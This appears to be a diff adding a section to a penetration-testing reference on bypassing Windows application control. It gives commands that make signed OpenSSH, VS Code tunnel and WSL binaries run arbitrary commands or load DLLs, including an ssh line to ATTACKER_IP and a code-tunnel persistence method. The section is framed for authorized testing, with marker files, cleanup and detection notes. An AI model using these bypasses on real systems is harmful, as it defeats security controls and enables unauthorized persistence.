@@ -86,6 +86,41 @@ When direct execution of unsigned binaries is blocked (AppLocker/SRP) or you wan
 
 `msbuild`/`installutil` live in the .NET framework directory (often AppLocker-allowed) and run arbitrary inline C# — compiled, so AMSI never sees it and the .csproj/.xml isn't signatured.
 
+### OpenSSH, VS Code's tunnel and WSL containers as proxies
+
+**Assumption:** a rule that allows what Microsoft signs runs only what Microsoft wrote, and a block list of the binaries
+above is complete.
+**Signal:** `C:\Windows\System32\OpenSSH\`, a `code-tunnel.exe` in a VS Code `bin\`, `C:\Program Files\WSL\wslc.exe`
+(Windows 11, WSL 2.9.3 or higher); in telemetry, one of them with a child or a DLL from a user's directory.
+
+| LOLBin | What it runs | Example |
+|---|---|---|
+| `ssh`, `scp`, `sftp` | A command as the connection's proxy; no server is needed | `ssh -o ProxyCommand="<CMD>" .` · `scp -o ProxyCommand="<CMD>" . localhost:.` · `sftp -o ProxyCommand="<CMD>" .` |
+| `scp`, `sftp` | A program in the place of `ssh.exe` (`sftp -S` wants its absolute path) | `scp -S "<CMD>" . localhost:.` · `sftp -D "<CMD>"` · `sftp -S "C:\Windows\System32\cmd.exe /c <CMD>" localhost` |
+| `ssh`, `scp`, `sftp` | A command during the key exchange, before any login: an SSH server must answer, so use your own | `ssh -o StrictHostKeyChecking=no -o "KnownHostsCommand=C:\Windows\System32\cmd.exe /c <CMD>" x@ATTACKER_IP` (`scp` wants each `\` doubled) |
+| `ssh`, `scp` | A DLL, local or on a share; one that does not export `C_GetFunctionList` ends the client early | `ssh -o PKCS11Provider="C:\\<dir>\\m.dll" x@ATTACKER_IP` |
+| `ssh-keygen` | A DLL; the program then fails with code 255, after `DllMain` ran | `ssh-keygen -D C:\<dir>\m.dll` |
+| `code-tunnel` | `<dir>\bin\code.cmd`, neither signed nor checked | `code-tunnel.exe version use stable --install-dir C:\<dir>`, then `code-tunnel.exe ext list` |
+| `wslc`, and `container.exe`, the same file under another name | A command in a Linux container with the user's files mounted | `wslc run --rm -v C:\Users\Public:/host <image> sh -c "<CMD>"` |
+
+**Test:** first run your own unsigned marker script or DLL directly: it must be blocked, or there is nothing to bypass.
+Then the same through one proxy. The OpenSSH options take the command's output for the connection and show none of it, so
+let the marker write a file: `cmd /c echo <marker> > C:\Users\Public\<marker>.txt`. Each file you place is a
+`state-change`, registered and removed. For `wslc`, take an image that `wslc image list` already shows: any other is
+pulled from a registry.
+**`code-tunnel` keeps its choice**, a persistence with a gate of its own: each later call that goes to the editor
+(`ext list`, a file to open) runs your script again, the user's calls too. Copy
+`%USERPROFILE%\.vscode\cli\versions.json` first; to undo, put the copy back, or delete the file where there was none.
+`version use stable` alone keeps your directory, and the file holds the path as character codes, so read it with
+`code-tunnel.exe version show`.
+**Proof:** the marker, written by a child of the signed binary or by the DLL inside it, while the direct run stays
+blocked.
+**Not it:** a host with no application control, where this changes the process tree and nothing else; a gain of rights:
+all of it runs as the same user; a jump host's `ProxyCommand` in the user's own `%USERPROFILE%\.ssh\config`. Options read
+from that file or by `-F` do not show on the command line: a detection that reads only the command line misses them.
+**Next:** what the policy allows → `references/windows-evasion-policy.md` § WDAC and signed-application bypasses; what the
+sensor sees of a container → `references/wsl.md`.
+
 ## AMSI bypass
 
 In-memory **PowerShell / VBScript / JScript** still passes through **AMSI**, which scans
